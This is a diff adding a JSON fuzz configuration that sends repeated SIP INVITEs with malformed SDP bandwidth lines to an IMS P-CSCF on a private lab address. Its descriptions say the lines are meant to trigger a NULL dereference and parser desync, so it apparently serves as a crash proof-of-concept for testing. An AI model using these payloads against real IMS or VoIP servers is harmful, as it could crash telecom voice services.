@@ -1,0 +1,107 @@
+{
+  "defaults": {
+    "type": "INVITE",
+    "transport": "UDP",
+    "dst_ip": "172.22.0.21",
+    "dst_port": 5060,
+    "iterations": 1,
+    "delay_ms": 0,
+    "base_params": {
+      "domain": "ims.mnc001.mcc001.3gppnetwork.org",
+      "from_user": "111111",
+      "msisdn": "222222",
+      "pcscf_host": "172.22.0.21",
+      "pcscf_port": 5060,
+      "contact_host": "172.22.0.21",
+      "contact_port": 5060
+    }
+  },
+  "sequence": [
+    {
+      "name": "Empty bandwidth line",
+      "description": "Send SDP with completely empty b= lines to trigger NULL deref in bandwidth parser.",
+      "iterations": 50,
+      "delay_ms": 100,
+      "fuzz_fields": {
+        "headers": {
+          "X-Probe-Id": "msv4627-empty-bandwidth"
+        },
+        "sdp": [
+          "v=0\r\no=111111 1001 1001 IN IP4 172.22.0.21\r\ns=MSV4627 Empty Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=\r\nm=audio 49170 RTP/AVP 0 8\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1001 1001 IN IP4 172.22.0.21\r\ns=MSV4627 Empty Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb= \r\nm=audio 49170 RTP/AVP 0 8\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1001 1001 IN IP4 172.22.0.21\r\ns=MSV4627 Empty Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=:\t\r\nm=audio 49170 RTP/AVP 0 8\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=sendrecv\r\n"
+        ]
+      }
+    },
+    {
+      "name": "Whitespace-only bandwidth line",
+      "description": "Keep only whitespace or tabs after b= to emulate tokenizer failure.",
+      "iterations": 60,
+      "delay_ms": 80,
+      "fuzz_fields": {
+        "headers": {
+          "X-Probe-Id": "msv4627-whitespace-bandwidth"
+        },
+        "sdp": [
+          "v=0\r\no=111111 1002 1002 IN IP4 172.22.0.21\r\ns=MSV4627 Whitespace Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=   \r\nm=audio 49172 RTP/AVP 0 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:96 AMR/8000\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1002 1002 IN IP4 172.22.0.21\r\ns=MSV4627 Whitespace Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=\t\r\nm=audio 49172 RTP/AVP 0 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:96 AMR/8000\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1002 1002 IN IP4 172.22.0.21\r\ns=MSV4627 Whitespace Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb= \t \r\nm=audio 49172 RTP/AVP 0 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:96 AMR/8000\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1002 1002 IN IP4 172.22.0.21\r\ns=MSV4627 Whitespace Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=    \r\nm=audio 49172 RTP/AVP 0 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:96 AMR/8000\r\na=sendrecv\r\n"
+        ]
+      }
+    },
+    {
+      "name": "Delimiter-less bandwidth line",
+      "description": "Remove the AS/CT colon delimiter or payload to confuse strtok_r logic.",
+      "iterations": 70,
+      "delay_ms": 60,
+      "fuzz_fields": {
+        "headers": {
+          "X-Probe-Id": "msv4627-no-delimiter"
+        },
+        "sdp": [
+          "v=0\r\no=111111 1003 1003 IN IP4 172.22.0.21\r\ns=MSV4627 No Colon Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=AS\r\nm=audio 49174 RTP/AVP 0 8 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=rtpmap:96 AMR/8000\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1003 1003 IN IP4 172.22.0.21\r\ns=MSV4627 No Colon Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=CT\r\nm=audio 49174 RTP/AVP 0 8 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=rtpmap:96 AMR/8000\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1003 1003 IN IP4 172.22.0.21\r\ns=MSV4627 No Colon Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=64\r\nm=audio 49174 RTP/AVP 0 8 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=rtpmap:96 AMR/8000\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1003 1003 IN IP4 172.22.0.21\r\ns=MSV4627 No Colon Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=:\r\nm=audio 49174 RTP/AVP 0 8 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=rtpmap:96 AMR/8000\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1003 1003 IN IP4 172.22.0.21\r\ns=MSV4627 No Colon Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=AS:\r\nm=audio 49174 RTP/AVP 0 8 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=rtpmap:96 AMR/8000\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1003 1003 IN IP4 172.22.0.21\r\ns=MSV4627 No Colon Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=:64\r\nm=audio 49174 RTP/AVP 0 8 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=rtpmap:96 AMR/8000\r\na=sendrecv\r\n"
+        ]
+      }
+    },
+    {
+      "name": "Multiple empty bandwidth lines",
+      "description": "Send several consecutive empty b= lines to repeatedly hit the parser.",
+      "iterations": 80,
+      "delay_ms": 50,
+      "fuzz_fields": {
+        "headers": {
+          "X-Probe-Id": "msv4627-multi-empty"
+        },
+        "sdp": [
+          "v=0\r\no=111111 1004 1004 IN IP4 172.22.0.21\r\ns=MSV4627 Multiple Empty Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=\r\nb=\r\nb=\r\nm=audio 49176 RTP/AVP 0 8 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=rtpmap:96 AMR/8000\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1004 1004 IN IP4 172.22.0.21\r\ns=MSV4627 Multiple Empty Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=\r\nb= \r\nb=\t\r\nb=:\r\nm=audio 49176 RTP/AVP 0 8 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=rtpmap:96 AMR/8000\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1004 1004 IN IP4 172.22.0.21\r\ns=MSV4627 Multiple Empty Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=\r\nb=AS\r\nb=\r\nb=:\t\r\nm=audio 49176 RTP/AVP 0 8 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=rtpmap:96 AMR/8000\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1004 1004 IN IP4 172.22.0.21\r\ns=MSV4627 Multiple Empty Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=:\r\nb= \r\nb=\t\r\nb=\r\nm=audio 49176 RTP/AVP 0 8 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=rtpmap:96 AMR/8000\r\na=sendrecv\r\n"
+        ]
+      }
+    },
+    {
+      "name": "Mixed valid and invalid bandwidth",
+      "description": "Mix valid AS/CT entries with empty lines to desync state machine.",
+      "iterations": 90,
+      "delay_ms": 40,
+      "fuzz_fields": {
+        "headers": {
+          "X-Probe-Id": "msv4627-mixed-bandwidth"
+        },
+        "sdp": [
+          "v=0\r\no=111111 1005 1005 IN IP4 172.22.0.21\r\ns=MSV4627 Mixed Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=AS:64\r\nb=\r\nb=CT:128\r\nb= \r\nm=audio 49178 RTP/AVP 0 8 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=rtpmap:96 AMR/8000\r\na=ptime:20\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1005 1005 IN IP4 172.22.0.21\r\ns=MSV4627 Mixed Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=\r\nb=AS:128\r\nb= \r\nb=CT:32\r\nm=audio 49178 RTP/AVP 0 8 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=rtpmap:96 AMR/8000\r\na=ptime:20\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1005 1005 IN IP4 172.22.0.21\r\ns=MSV4627 Mixed Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=CT:64\r\nb=AS:32\r\nb=\r\nb=\r\nm=audio 49178 RTP/AVP 0 8 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=rtpmap:96 AMR/8000\r\na=ptime:20\r\na=sendrecv\r\n",
+          "v=0\r\no=111111 1005 1005 IN IP4 172.22.0.21\r\ns=MSV4627 Mixed Bandwidth\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nb=AS:256\r\nb=\t\r\nb=\r\nb=CT:16\r\nm=audio 49178 RTP/AVP 0 8 96\r\na=rtpmap:0 PCMU/8000\r\na=rtpmap:8 PCMA/8000\r\na=rtpmap:96 AMR/8000\r\na=ptime:20\r\na=sendrecv\r\n"
+        ]
+      }
+    }
+  ]
+}
